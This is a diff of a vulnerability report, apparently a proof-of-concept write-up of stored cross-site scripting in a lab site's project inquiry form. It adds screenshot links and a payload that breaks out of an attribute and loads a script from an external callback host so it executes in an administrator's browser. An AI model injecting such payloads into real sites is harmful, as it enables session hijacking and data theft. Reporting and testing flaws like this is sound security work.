@@ -14,30 +14,37 @@ The project inquiry form stores user-supplied content from fields such as Full N
 5. Sign in to the authorized lab admin interface at https://freelance.pwnedbox.site/admin/login.php.
 6. Open the submitted inquiry and verify script execution using the test callback dashboard.
 
+**Payload Used:**
+
+```html
+'"><script src=https://xss.report/c/yash0801></script>
+```
+
 ## POC (Proof of Concept)
 
 **Screenshot 1 – XSS Test Input in the Project Inquiry Form**
 
-<
+<img width="959" height="503" alt="image" src="https://github.com/user-attachments/assets/743dc0dc-a59c-4bca-b729-6d994a7eacd9" />
 
 **Screenshot 2 – Successful Inquiry Submission Confirmation**
 
-<
+<img width="958" height="506" alt="image" src="https://github.com/user-attachments/assets/71182abb-fac4-4d3e-aec4-41bce686e039" />
+
 **Screenshot 3 – Lab Administrative Authentication Page**
 
-<
+<img width="959" height="506" alt="image" src="https://github.com/user-attachments/assets/ff8048bd-4668-481d-8ede-07b58cce3698" />
 
 **Screenshot 4 – Submitted Inquiry Loaded in the Administrative Dashboard**
 
-<
+<img width="959" height="503" alt="image" src="https://github.com/user-attachments/assets/a23df30b-e0a0-4018-8d74-48f1c94f3674" />
 
 **Screenshot 5 – Callback Evidence from the Administrative Inquiry Page**
 
-<
+<img width="959" height="502" alt="image" src="https://github.com/user-attachments/assets/890c9be3-5eec-4c29-8026-07d84279d2dc" />
 
 **Screenshot 6 – Injected Markup and Script Execution Evidence in the DOM**
 
-<
+<img width="959" height="504" alt="image" src="https://github.com/user-attachments/assets/91620852-5b2b-4fa8-aac2-c2e4b88425cf" />
 
 ## Impact
 - Injected JavaScript may execute within an authenticated administrator's browser.
